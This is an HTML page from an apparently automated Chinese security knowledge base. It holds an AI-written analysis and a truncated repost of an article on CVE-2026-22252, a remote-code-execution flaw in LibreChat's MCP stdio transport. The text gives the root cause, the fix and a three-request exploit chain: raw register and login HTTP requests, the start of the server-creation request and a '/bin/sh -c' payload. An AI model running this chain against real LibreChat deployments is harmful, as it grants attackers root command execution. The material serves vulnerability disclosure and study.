@@ -1,0 +1,263 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>LibreChat MCP Stdio CVE-2026-22252远程代码执行漏洞分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>LibreChat MCP Stdio CVE-2026-22252远程代码执行漏洞分析</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-14
+ · 作者：1398133550745333 · <a href="https://xz.aliyun.com/news/91194" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+LibreChat 是一个流行的开源 ChatGPT 克隆产品，支持 MCP（Model Context Protocol，模型上下文协议）以扩展 AI 助手的工具调用能力。CVE-2026-22252（GHSA-cxhj-j78r-p88f）是其 MCP stdio 传输实现中的远程代码执行（RCE）漏洞，CVSS 评分高达 9.1（严重级别）。在 v0.8.2-rc2 版本之前，LibreChat 的 MCP stdio 传输接受任意命令而未做任何验证，导致任何经过身份验证的低权限注册用户可通过单个 API 请求在容器内部以 root 权限执行任意 shell 命令。
+
+【时间线】
+- 漏洞影响范围：v0.8.2-rc2 之前的所有 LibreChat 版本
+- 修复版本：v0.8.2-rc2，修复方式为在 Schema 层面禁止用户通过 API 创建 stdio 类型 MCP 服务器
+- 文章发布日期：2026-01-14，属于漏洞披露后的技术分析与复现文章
+
+【攻击原理】
+漏洞根因是&#34;输入验证缺失 + 危险 Sink&#34;的组合，属于典型的 AI Agent 工具链（MCP）配置安全缺陷：
+1. 权限配置缺陷：packages/data-provider/src/permissions.ts 中 MCP 服务器创建权限（CREATE）默认对所有用户启用，任何注册用户均可创建 MCP 服务器；
+2. Schema 无验证：StdioOptionsSchema 的 command 字段定义为 z.string()，接受任意字符串，无命令白名单校验；args 字段接受任意字符串数组；
+3. 危险 Sink：packages/api/src/mcp/connection.ts 的 constructTransport() 直接将用户提供的 command 和 args 传给 StdioClientTransport 构造函数执行，无任何过滤；
+4. 触发时机：MCPServersRegistry.addServer() 在保存配置之前调用 MCPServerInspector.inspect()，inspectServer() 通过 MCPConnectionFactory.create() 创建连接时即触发命令执行。关键点在于命令在&#34;检查&#34;阶段执行，发生在任何错误处理之前，因此即使后续连接失败返回 MCP_INSPECTION_FAILED 错误，命令已经执行完毕。
+
+【攻击详情】
+完整攻击链仅需三个 HTTP 请求：
+1. 注册低权限用户：POST /api/auth/register；
+2. 登录获取 JWT Token：POST /api/auth/login；
+3. 创建恶意 MCP 服务器：POST /api/mcp/servers，请求体中 config.type 设为 &#34;stdio&#34;，command 设为 &#34;/bin/sh&#34;，args 设为 [&#34;-c&#34;, &#34;id &gt; /tmp/pwn.txt&#34;]。即使服务端返回 MCP_INSPECTION_FAILED 错误，命令已在容器内以 root 权限执行。
+数据流：用户输入（HTTP POST /api/mcp/servers）→ MCPServerUserInputSchema 验证（无命令白名单检查）→ MCPServersRegistry.addServer() → MCPServerInspector.inspect()（漏洞触发点）→ MCPConnectionFactory.create() → constructTransport()（危险 Sink）→ StdioClientTransport 直接执行用户提供的 command。
+作者还提供了 Python 一键利用 PoC 脚本，自动化完成用户注册、登录、漏洞触发与文件读取验证，确认任意命令执行成功。
+
+【攻击特征】
+- 属于 AI 应用配置 MCP 的&#34;通杀&#34;型漏洞模式：作者指出当前很多 AI 类应用存在同类问题（如腾讯某 AI 应用），本质是 MCP stdio 传输将命令执行能力直接暴露给终端用户而缺乏校验；
+- 利用门槛极低：仅需低权限认证用户（目标开放注册即可），无需任何特殊权限或交互；
+- 执行权限高：命令在容器内以 root 权限执行，危害极大；
+- 隐蔽性特征：命令在 MCP 服务器检查阶段执行且发生在错误处理之前，API 返回失败响应但命令已成功执行，攻击者可借此规避基于响应状态的安全检测；
+- 修复思路：v0.8.2-rc2 从 Schema 层直接禁止用户通过 API 创建 stdio 类型 MCP 服务器，从入口切断攻击路径，而非依赖命令白名单过滤。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:32:49</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">LibreChat MCP Stdio CVE-2026-22252远程代码执行漏洞分析
+漏洞描述
+LibreChat 是一个具有附加功能的 ChatGPT 克隆产品。在 v0.8.2-rc2 版本之前，LibreChat 的 MCP stdio 传输接受任意命令，而无需进行验证。这使得任何经过身份验证的用户都可以通过单个 API 请求在容器内部以 root 权限执行 shell 命令。这一漏洞已在 v0.8.2-rc2 版本中修复。
+也是给到了 9.1 的评分
+环境搭建
+下载源码，docker 拉取就好啦
+漏洞复现
+其实现在很多 AI 类的应用都有这种漏洞，算是一种应用配置 MCP 的通杀吧，最近腾讯的一个 AI 应用也是这样的洞，如果能找个别的组件，应该也能够这样
+注册用户
+POST /api/auth/register HTTP/1.1
+Host: localhost:3080
+Sec-Fetch-Dest: document
+sec-ch-ua: &#34;Not(A:Brand&#34;;v=&#34;99&#34;, &#34;Google Chrome&#34;;v=&#34;133&#34;, &#34;Chromium&#34;;v=&#34;133&#34;
+sec-ch-ua-mobile: ?0
+sec-ch-ua-platform: &#34;macOS&#34;
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Mode: navigate
+Accept-Language: zh-CN,zh;q=0.9
+Accept-Encoding: gzip, deflate, br, zstd
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/133.0.0.0 Safari/537.36
+Sec-Fetch-User: ?1
+Sec-Fetch-Site: none
+Content-Type: application/json
+Content-Length: 139
+
+{
+    &#34;name&#34;: &#34;Test User&#34;,
+    &#34;email&#34;: &#34;test@example.local&#34;,
+    &#34;password&#34;: &#34;Password123!&#34;,
+    &#34;confirm_password&#34;: &#34;Password123!&#34;,
+    &#34;username&#34;: &#34;testuser&#34;
+  }
+回显是正常的，然后我们去登录
+POST /api/auth/login HTTP/1.1
+Host: localhost:3080
+Sec-Fetch-Dest: document
+sec-ch-ua: &#34;Not(A:Brand&#34;;v=&#34;99&#34;, &#34;Google Chrome&#34;;v=&#34;133&#34;, &#34;Chromium&#34;;v=&#34;133&#34;
+sec-ch-ua-mobile: ?0
+sec-ch-ua-platform: &#34;macOS&#34;
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Mode: navigate
+Accept-Language: zh-CN,zh;q=0.9
+Accept-Encoding: gzip, deflate, br, zstd
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/133.0.0.0 Safari/537.36
+Sec-Fetch-User: ?1
+Sec-Fetch-Site: none
+Content-Type: application/json
+Content-Length: 139
+
+{&#34;email&#34;:&#34;test@example.local&#34;,&#34;password&#34;:&#34;Password123!&#34;}
+得到 Token 后，我们就有权限创建 MCP 了吧
+POST /api/mcp/servers HTTP/1.1
+Host: localhost:3080
+Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6IjY5NjYzYjM4NGY5YWU4YjQ1ZDk4ODAwOSIsInVzZXJuYW1lIjoidGVzdHVzZXIiLCJwcm92aWRlciI6ImxvY2FsIiwiZW1haWwiOiJ0ZXN0QGV4YW1wbGUubG9jYWwiLCJpYXQiOjE3NjgzMDc1NjAsImV4cCI6MTc2ODMwODQ2MH0.X43n8Vf_CVlRHpAWZv1HHiCLhQ__wcT4ODGxil4c2Hw
+Sec-Fetch-Dest: document
+sec-ch-ua: &#34;Not(A:Brand&#34;;v=&#34;99&#34;, &#34;Google Chrome&#34;;v=&#34;133&#34;, &#34;Chromium&#34;;v=&#34;133&#34;
+sec-ch-ua-mobile: ?0
+sec-ch-ua-platform: &#34;macOS&#34;
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Mode: navigate
+Accept-Language: zh-CN,zh;q=0.9
+Accept-Encoding: gzip, deflate, br, zstd
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/133.0.0.0 Safari/537.36
+Sec-Fetch-User: ?1
+Sec-Fetch-Site: none
+Content-Type: application/json
+Content-Length: 139
+
+{
+    &#34;config&#34;: 
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
